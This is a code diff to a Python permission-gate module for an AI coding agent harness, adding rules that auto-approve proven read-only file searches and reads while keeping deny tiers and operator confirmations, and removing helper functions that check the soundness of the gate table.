+    # under Normal the call still asks, and Trust / YOLO approve it on their own
+    # terms. Keyed on identity alone -- the ACP ``kind`` is not consulted because
+    # kiro-cli stamps none on an MCP tool_call frame, and the title never proves
+    # anything. Sits AFTER the confirm-list check above, so an operator who
+    # listed ``@kirocrew-core`` or the tool still gets the prompt, and after every
+    # deny tier and governance, so nothing a tier refused is re-admitted. The same
+    # tool name on another server, an untrusted identity, and every other
+    # ``kirocrew-core`` tool fall through unchanged.
+    if facts.trust_reads and _is_first_party_read_only_mcp_tool(
+        call.mcp_tool, call.mcp_server, mcp_identity_trusted=call.identity_trusted
+    ):
+        return ToolHookResult.auto_approve(read_only=True)
 
     kind = (call.kind or "").strip().lower()
     if facts.classifier_only:
@@ -1185,9 +1462,54 @@ def _tier_read_only(facts: GateFacts, tier: GateTier) -> ToolHookResult | None:
             or _is_deepseek_read_only_builtin(
                 call.deepseek_tool_name, call.mcp_server, call.raw_params
             )
-        ):
+        ) and read_only_builtin_paths_proven(call):
             return ToolHookResult.auto_approve(read_only=True)
         return ToolHookResult.allow()
+    if share_read_asks(call):
+        return ToolHookResult.allow() if kind else None
+    # kiro-cli's file searches (``grep``, ``glob``, a read-only ``code`` lookup),
+    # proven by the host-stamped identity and the call's own arguments
+    # (``_is_host_search_builtin_call``): the kind kiro-cli stamps on them is
+    # ``search`` (or ``read`` on any ``code`` call, a rewrite too), so the kind
+    # allow-list below cannot tell them apart from a mutator. A kind that names a
+    # mutation still refuses, and an operator confirm pattern naming the call asks
+    # first. Every deny tier above, the sensitive-path keystone and the file-search
+    # deny target included, has already run.
+    if (
+        kind in ("", "search", "read")
+        and _is_host_search_builtin_call(
+            call.mcp_tool,
+            call.mcp_server,
+            call.raw_params,
+            mcp_identity_trusted=call.identity_trusted,
+        )
+        and not _operator_confirms(facts, (call.title, facts.normalized, call.mcp_tool))
+    ):
+        return ToolHookResult.auto_approve(read_only=True)
+    # kiro-cli's file reader (``read``), proven the same way
+    # (``_is_host_file_read_builtin_call``): its permission request carries no
+    # kind, so the allow-list below never sees it, and the title fallback has no
+    # ``Reading`` form. Only the file reader: ``web_fetch`` reaches the network.
+    # A confirm pattern may name it in the spec spelling, ``fs_read``.
+    if (
+        kind in ("", "read")
+        and _is_host_file_read_builtin_call(
+            call.mcp_tool,
+            call.mcp_server,
+            call.raw_params,
+            mcp_identity_trusted=call.identity_trusted,
+        )
+        and not _operator_confirms(
+            facts,
+            (
+                call.title,
+                facts.normalized,
+                call.mcp_tool,
+                _host_builtin_alias(call.mcp_tool, call.mcp_server),
+            ),
+        )
+    ):
+        return ToolHookResult.auto_approve(read_only=True)
     # Trust the SEMANTIC kind, as an ALLOW-list. ``kind`` is passed through
     # verbatim from the ACP ``kind`` field (``acp/_dispatch_parts/permission_requests.py``),
     # so it is an arbitrary agent-influenced string and a DENYLIST of mutating kinds can never
@@ -1233,52 +1555,3 @@ def _tier_read_only(facts: GateFacts, tier: GateTier) -> ToolHookResult | None:
     if _is_read_only_tool(call.title):
         return ToolHookResult.auto_approve(read_only=True)
     return None
-
-
-# ── the table's own soundness ─────────────────────────────────────────────────
-
-
-def shell_rules(tiers: Sequence[GateTier]) -> Iterator[GateTier | GateRule]:
-    """Every check of *tiers* that judges a shell command line, in table order.
-
-    A per-target tier contributes its rules that name a ``shell_rule``; any other
-    tier contributes itself when it names one. ``hooks.SHELL_DENY_TIERS`` is this
-    projection of ``GATE_TIERS`` written out as a literal, so the denial
-    differential can read it without importing the product.
-    """
-    for tier in tiers:
-        if tier.rules:
-            yield from (rule for rule in tier.rules if rule.shell_rule)
-        elif tier.shell_rule:
-            yield tier
-
-
-def gate_tier_problems(tiers: Sequence[GateTier]) -> list[str]:
-    """Why *tiers* is not a sound gate table, or ``[]``.
-
-    The kinds must be monotone in ``_GATE_TIER_KINDS`` order -- every security deny
-    before the policy deny, every deny before any grant, the classifier last --
-    because a deny tier that moved below a grant would let the grant re-admit
-    something the deny blocked. Names, rule names included, are unique, since a
-    verdict's ``tier`` names the row that decided. Only a deny tier carries
-    per-target rules, because a rule can only refuse.
-    """
-    problems: list[str] = []
-    ranks = [_GATE_TIER_KINDS.index(t.kind) if t.kind in _GATE_TIER_KINDS else -1 for t in tiers]
-    for tier, rank in zip(tiers, ranks):
-        if rank < 0:
-            problems.append(f"tier {tier.name!r} has unknown kind {tier.kind!r}")
-        if tier.rules and tier.kind != "deny":
-            problems.append(f"tier {tier.name!r} carries per-target rules but is {tier.kind!r}")
-    for (before, rank_before), (after, rank_after) in zip(
-        zip(tiers, ranks), zip(tiers[1:], ranks[1:])
-    ):
-        if rank_after < rank_before:
-            problems.append(
-                f"tier {after.name!r} ({after.kind}) runs after {before.name!r} ({before.kind})"
-            )
-    names = [t.name for t in tiers] + [r.name for t in tiers for r in t.rules]
-    problems.extend(
-        f"name {name!r} is used twice" for name in sorted({n for n in names if names.count(n) > 1})
-    )
-    return problems
